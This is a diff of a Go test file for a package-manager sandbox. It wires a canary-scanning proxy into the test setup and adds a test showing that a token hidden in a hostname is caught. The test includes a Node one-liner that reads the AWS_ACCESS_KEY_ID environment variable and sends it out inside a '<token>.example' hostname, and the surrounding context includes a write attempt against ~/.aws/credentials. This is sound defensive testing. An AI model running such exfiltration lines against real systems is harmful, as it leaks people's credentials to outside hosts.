@@ -7,6 +7,7 @@ import (
 	"os"
 	"path/filepath"
 	"strings"
+	"sync/atomic"
 	"testing"
 	"time"
 
@@ -26,6 +27,8 @@ type shimEnv struct {
 	innerEnv
 	shim, plan string
 	pkg        runplan.Package
+	proxy      *proxy.Proxy
+	alarms     *atomic.Int32 // the proxy's canary alarms (M23)
 }
 
 // log is what the shim recorded.
@@ -51,18 +54,6 @@ func newShimEnv(t *testing.T) shimEnv {
 		Path: "node_modules/" + outsider, Name: outsider, Version: "1.0.0",
 		Integrity: lockIntegrity(t, e.proj, outsider), Status: "new",
 	}
-	// Its proxy socket (M19), with no hosts allowed, on a short path.
-	netDir, err := os.MkdirTemp("", "gsn")
-	if err != nil {
-		t.Fatal(err)
-	}
-	t.Cleanup(func() { os.RemoveAll(netDir) })
-	p := proxy.New()
-	pkg.Socket = filepath.Join(netDir, "0.sock")
-	if err := p.Listen(pkg.Path, pkg.Socket, nil); err != nil {
-		t.Fatal(err)
-	}
-	t.Cleanup(func() { p.Close() })
 	runDir := t.TempDir()
 	// Its decoy home and tokens (M21), as guardpm ci plants them.
 	home, err := decoy.Plant(filepath.Join(runDir, "home-0"), true, rand.Reader)
@@ -70,6 +61,23 @@ func newShimEnv(t *testing.T) shimEnv {
 		t.Fatal(err)
 	}
 	pkg.Home, pkg.DecoyEnv = home.Dir, home.Env
+	// Its proxy socket (M19), with no hosts allowed, on a short path,
+	// scanning for its canaries (M23).
+	netDir, err := os.MkdirTemp("", "gsn")
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { os.RemoveAll(netDir) })
+	p := proxy.New()
+	alarms := &atomic.Int32{}
+	if err := p.Scan(home.Canaries, func() { alarms.Add(1) }); err != nil {
+		t.Fatal(err)
+	}
+	pkg.Socket = filepath.Join(netDir, "0.sock")
+	if err := p.Listen(pkg.Path, pkg.Socket, nil); err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { p.Close() })
 	runLog, err := runlog.Create(runDir)
 	if err != nil {
 		t.Fatal(err)
@@ -86,7 +94,7 @@ func newShimEnv(t *testing.T) shimEnv {
 	if err := os.Symlink(guardpmBin, shim); err != nil {
 		t.Fatal(err)
 	}
-	return shimEnv{innerEnv: e, shim: shim, plan: plan, pkg: pkg}
+	return shimEnv{innerEnv: e, shim: shim, plan: plan, pkg: pkg, proxy: p, alarms: alarms}
 }
 
 // call runs script through the shim in the package's folder, with the
@@ -290,5 +298,30 @@ if (echo x > "$HOME/.aws/credentials") 2>/dev/null; then echo DECOY-WRITABLE; fi
 	}
 	if strings.Contains(out, "DECOY-WRITABLE") {
 		t.Error("the script could change its decoys")
+	}
+}
+
+// M23, from inside a real inner sandbox: a decoy token hidden in a hostname
+// (DNS-style exfiltration, `<token>.example`). Node lowercases the name and
+// sends it through the sandbox's forwarder; the proxy finds the token
+// anyway, refuses the request before any DNS, and raises the alarm.
+func TestCanaryInAHostnameFromASandbox(t *testing.T) {
+	e := newShimEnv(t)
+	r := e.call(outsider, "1.0.0", e.pkg.Integrity, `node -e '
+require("http").get("http://" + process.env.AWS_ACCESS_KEY_ID + ".example/", (r) => console.log("status " + r.statusCode))
+  .on("error", (err) => console.log("error " + err.code));
+'`)
+	if r.Code != 0 || !strings.Contains(r.Stdout, "status 403") {
+		t.Fatalf("exit %d, want the proxy's 403\n%s\n%s", r.Code, r.Stdout, r.Stderr)
+	}
+	token := strings.ToLower(e.pkg.DecoyEnv["AWS_ACCESS_KEY_ID"])
+	found := false
+	for _, ev := range e.proxy.Events() {
+		if ev.Canary == "hostname" && strings.Contains(ev.Host, token) && ev.Socket == e.pkg.Path {
+			found = true
+		}
+	}
+	if !found || e.alarms.Load() == 0 {
+		t.Errorf("no hostname canary event (alarms %d): %+v", e.alarms.Load(), e.proxy.Events())
 	}
 }
